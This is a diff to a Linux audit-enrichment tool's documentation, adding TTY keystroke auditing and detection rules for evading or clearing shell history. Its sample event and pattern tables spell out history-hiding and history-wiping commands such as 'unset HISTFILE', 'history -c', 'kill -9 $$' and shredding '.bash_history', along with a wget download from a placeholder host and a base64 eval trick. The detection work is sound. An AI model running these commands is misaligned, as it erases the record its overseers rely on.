@@ -113,6 +113,7 @@ connection. The original records stay unchanged next to `EVENT`.
 | 130 | AccountChange | a user or group was added, deleted or changed | — |
 | 131 | ProcessCrash | a process ended abnormally (core-dumping signal) | — |
 | 133 | FirewallConfigChange | the kernel firewall (netfilter) configuration changed | — |
+| 134 | TerminalInput | what was typed in an interactive session: the kernel's TTY audit records (`TTY`, `pam_tty_audit`, `deploy.sh --tty-audit`), with the lines in `EVENT.Terminal` and the lines that hide or clear the shell history (section "Terminal input") | — |
 | 135 | ServiceStateChange | another systemd service started or stopped | — (Sysmon 4 covers only Sysmon itself) |
 | 140 | IntegrityCheck | result of the audit configuration integrity check (OK / ALERT / BASELINE) | — |
 | 141 | CapacityWarning | the capacity monitor's warning or alert (above the ceiling, queue filling, records lost) | — |
@@ -149,6 +150,7 @@ event also has a `SYSCALL` record:
 | `USER` | 142 | text starts with `auditd-modular-procwatch` (any other) |
 | `USER` | 143 | text starts with `auditd-modular-enrich` |
 | `BPF` | 122 | — |
+| `TTY` | 134 | — |
 
 The "text" of a `USER` record is its `msg` value. When the text contains `key: value` parts, Laurel splits it
 into an object and the text is in `msg.text` (lab-observed: `auditd-modular-integrity OK: ...` arrives as
@@ -293,6 +295,12 @@ process they start; `laurel/config.toml`) and the program is not a web server it
 label). The `auid` is not looked at: for everything a service starts it is unset. The event keeps its other DETs
 (DET-001). The fast path leaves such a line to the reference path (a cheap pattern on the line).
 
+**After step 2: terminal input.** An EventID 134 event gets `EVENT.Terminal` (section "Terminal input") and, for
+lines that keep commands out of the shell history, DET-095 and T1690, for lines that clear it, DET-096 and T1070.003.
+An EventID 16 event whose `CONFIG_CHANGE` is `op=tty_set` with `new-enabled` not 0 (TTY auditing turned on, which
+`pam_tty_audit` does at each login) gets DET-094 instead of DET-078, and no MITRE; turned off (`new-enabled=0`), it keeps
+DET-078 and T1685.004. The fast path leaves lines with a `TTY` record to the reference path.
+
 **After step 2: encrypted DNS.** An EventID 3 event from a `connect` gets DET-092 and T1071.004 added when the destination port
 is 853 (DNS over TLS, RFC 7858), and DET-093 when the destination is a public resolver of Cloudflare, Google or Quad9 on
 port 443 (DNS over HTTPS, RFC 8484; the addresses are in `rust/src/bin/enrich/dns_enc.rs`, each from the provider's own
@@ -425,6 +433,7 @@ Records of step 1 add (before the key's entries):
 | `USER` `auditd-modular-exewatch DELETED` | DET-086 | from the registry |
 | `USER` `auditd-modular-exewatch MEMFD` | DET-087 | from the registry |
 | `USER` `auditd-modular-dnswatch QUERY` | DET-088 | from the registry (none: hunting telemetry) |
+| `TTY` | DET-094 | from the registry (none: hunting telemetry) |
 
 `MITRE` is the union, in order, of the techniques the registry gives for each listed DET (a parent technique is
 left out when its sub-technique is listed), except for DET-076, which is narrowed per record as above. A key that
@@ -603,6 +612,64 @@ to the journal too, queries go to the audit trail only (`--print` also prints th
 processes; the `fd` directory is mode 0500 of its owner), `CAP_AUDIT_READ`
 (audit trail) and `CAP_AUDIT_WRITE` (its records); it runs as the Laurel user. Install: `deploy.sh --dnswatch`
 (part of `--all`).
+## Terminal input (TTY audit)
+With TTY auditing on (`deploy.sh --tty-audit`: `pam_tty_audit`, off by default), the kernel records what is typed on
+a terminal by the users it is on for, and writes it as a `TTY` record ([pam_tty_audit(8)](https://man7.org/linux/man-pages/man8/pam_tty_audit.8.html)).
+Laurel keeps the record as `"TTY":[{"pid":..,"ses":..,"comm":"bash","data":" echo x%0did%0d",...}]` (lab: `%XX` for
+bytes outside printable ASCII and for `%` and `+`; `%0d` is Enter, `%7f` Backspace). The event is EventID 134, and the
+enricher adds `EVENT.Terminal`:
+
+```json
+"EVENT":{"EventID":134,"EventName":"TerminalInput","DET":["DET-094","DET-079","DET-095","DET-096"],"MITRE":["T1690","T1070.003"],
+ "Terminal":{"Program":"bash","ProcessId":59811,"Session":1,"User":"root","LoginUser":"alice",
+  "Lines":[" wget http://192.0.2.20/x","unset HISTFILE","history -c","exit"],
+  "HistoryEvasion":[{"Pattern":"leading_space","Line":" wget http://192.0.2.20/x","DET":"DET-095","MITRE":["T1690"]},
+                    {"Pattern":"unset_histfile","Line":"unset HISTFILE","DET":"DET-095","MITRE":["T1690"]},
+                    {"Pattern":"history_clear","Line":"history -c","DET":"DET-096","MITRE":["T1070.003"]}]}}
+```
+
+| Field | Meaning |
+| :--- | :--- |
+| `Program`, `ProcessId`, `Session`, `User`, `LoginUser` | `comm`, `pid`, `ses`, `UID`, `AUID` of the first `TTY` record (the program that read the input) |
+| `Lines` | the lines typed, after the editing keys: Backspace and `^H` remove a character, `^U` the line, `^W` a word, `^C` drops the line (not run); Enter ends a line; the last line may be unfinished. Tab (completion) stays as `\t` |
+| `EditedLines` | positions in `Lines` of lines where arrow, Home/End or other control keys were used: the cursor moved or a history line was recalled, so the text may differ from what ran. Absent when none |
+| `HistoryEvasion` | one entry per pattern found in a line (below); only when `Program` is a shell (`bash`, `sh`, `dash`, `zsh`, `ksh`, `mksh`, `fish`, ...). Absent when none |
+
+Patterns (`rust/src/bin/enrich/tty.rs`). DET-095, T1690 Prevent Command History Logging:
+
+| Pattern | Matches |
+| :--- | :--- |
+| `leading_space` | the line starts with a space: not saved when bash's `HISTCONTROL` has `ignorespace` or `ignoreboth` (Ubuntu's default `.bashrc`) or zsh has `HIST_IGNORE_SPACE` |
+| `unset_histfile` | `unset HISTFILE` |
+| `histfile_set` | `HISTFILE=...` (any value, `export`/`declare -x`/`typeset` too) |
+| `histsize_zero` | `HISTSIZE=0`, `HISTFILESIZE=0` |
+| `histcontrol_set` | `HISTCONTROL=...`, `HISTIGNORE=...` |
+| `history_off` | `set +o history`, `shopt -uo history` |
+| `kill_shell` | `kill -9 $$` (and `-KILL`, `-s KILL`, `$BASHPID`): the shell ends without saving its history |
+| `shell_without_history` | `bash +o history`, `fish --private` / `-P` |
+| `zsh_history_option` | `setopt HIST_IGNORE_SPACE` (any case, underscores optional), `fc -p` |
+| `tool_history_off` | `MYSQL_HISTFILE=`, `PSQL_HISTORY=`, `NODE_REPL_HISTORY=`, `REDISCLI_HISTFILE=`, `LESSHISTFILE=`, `PYTHON_HISTORY=` |
+
+DET-096, T1070.003 Clear Command History:
+
+| Pattern | Matches |
+| :--- | :--- |
+| `history_clear` | `history -c` |
+| `history_delete` | `history -d N` |
+| `history_file_wipe` | a history file (`.bash_history`, `.zsh_history`, `.python_history`, `.mysql_history`, `.psql_history`, `.node_repl_history`, `.rediscli_history`, `.lesshst`, `fish_history`, `$HISTFILE`) named with `rm`, `shred`, `truncate`, `unlink`, `ln`, a `>` redirection into it, or `cp`/`mv`/`dd` from `/dev/null` |
+
+When the record is written: the kernel buffers the input of each process and writes it when the buffer is full
+(4 096 bytes), when the terminal switches between line mode and character mode, or when the process ends
+(`drivers/tty/tty_audit.c`). bash and zsh read in character mode the whole session, so their input usually arrives in
+one record when the shell exits (lab: one record at `exit`, in the `exit_group` event of the shell, which is then 134
+instead of 5 and keeps DET-079 of its key `process_end`). Input typed with echo off (password prompts) is not recorded unless `log_passwd` is set; other input
+is, including secrets typed on a command line. Programs other than shells (editors, `mysql`, `python`) are recorded too:
+their keys are in `Lines`, without patterns.
+
+Limits: a pattern is a guess on text; a command built at run time (`eval "$(echo dW5zZXQ...|base64 -d)"`), an alias
+or a function hides it. A root user can turn TTY auditing off for a process (`AUDIT_TTY_SET`): that is a
+`CONFIG_CHANGE op=tty_set new-enabled=0` record (EventID 16, DET-078), and the PAM files are watched (DET-019).
+
 ## Cost
 On the lab host the enricher uses ≈ 6–7% of a core at 3 000 events/s with `EVENT` (4–6% before); offline,
 1.5× the CPU of the version without it (2.54 s instead of 1.71 s for 129 707 events), ≈ 6 µs per event.
@@ -626,6 +693,8 @@ Events with `EVENT.Process`/`EVENT.Network` (3, 125) are parsed instead of patch
   the end time is the 5 event's time, the exit status `SYSCALL.ARGV[0]`.
 - Persistence file writes: `EVENT.EventID = 11 AND EVENT.DET IN ("DET-015", "DET-016", ...)`.
 - Unclassified events, to extend this table: `EVENT.EventID = 0`, grouped by record type.
+- Commands kept out of the shell history or history cleared: `EVENT.DET IN ("DET-095", "DET-096")`; what was
+  typed: `EVENT.Terminal.Lines` of `EVENT.EventID = 134`.
 
 ## Keeping code and document in step
 `rust/tables.json` holds these tables as data (built into `auditd-modular-enrich`). `tests/event-ids/check.py`
@@ -635,6 +704,7 @@ Change this file first, then `rust/tables.json`, then rebuild (`sh scripts/build
 
 ## Sources
 - Sysmon event IDs and names: [Sysmon (Microsoft Learn)](https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon).
+- TTY audit: [pam_tty_audit(8)](https://man7.org/linux/man-pages/man8/pam_tty_audit.8.html), [drivers/tty/tty_audit.c](https://github.com/torvalds/linux/blob/master/drivers/tty/tty_audit.c) (when the input is written), [kernel/audit.c](https://github.com/torvalds/linux/blob/master/kernel/audit.c) (`op=tty_set`); history: [bash(1)](https://man7.org/linux/man-pages/man1/bash.1.html), [zsh options](https://zsh.sourceforge.io/Doc/Release/Options.html), [fish(1)](https://fishshell.com/docs/current/cmds/fish.html).
 - Audit record types (`CONFIG_CHANGE`, `NETFILTER_CFG`, `ANOM_ABEND`, `BPF`, ...): [linux/audit.h](https://github.com/torvalds/linux/blob/master/include/uapi/linux/audit.h).
 - DNS: [RFC 1035](https://www.rfc-editor.org/rfc/rfc1035) (message format, name compression), [RFC 3596](https://www.rfc-editor.org/rfc/rfc3596) (`AAAA`), [packet(7)](https://man7.org/linux/man-pages/man7/packet.7.html), [sock_diag(7)](https://man7.org/linux/man-pages/man7/sock_diag.7.html), [proc_pid_fd(5)](https://man7.org/linux/man-pages/man5/proc_pid_fd.5.html), [netlink(7)](https://man7.org/linux/man-pages/man7/netlink.7.html) (audit multicast group), [capabilities(7)](https://man7.org/linux/man-pages/man7/capabilities.7.html) (`CAP_AUDIT_READ`, `CAP_NET_RAW`).
 - Process events connector: [linux/cn_proc.h](https://github.com/torvalds/linux/blob/master/include/uapi/linux/cn_proc.h), [kernel/cn_proc.c](https://github.com/torvalds/linux/blob/master/drivers/connector/cn_proc.c); exit status: [wait(2)](https://man7.org/linux/man-pages/man2/wait.2.html).
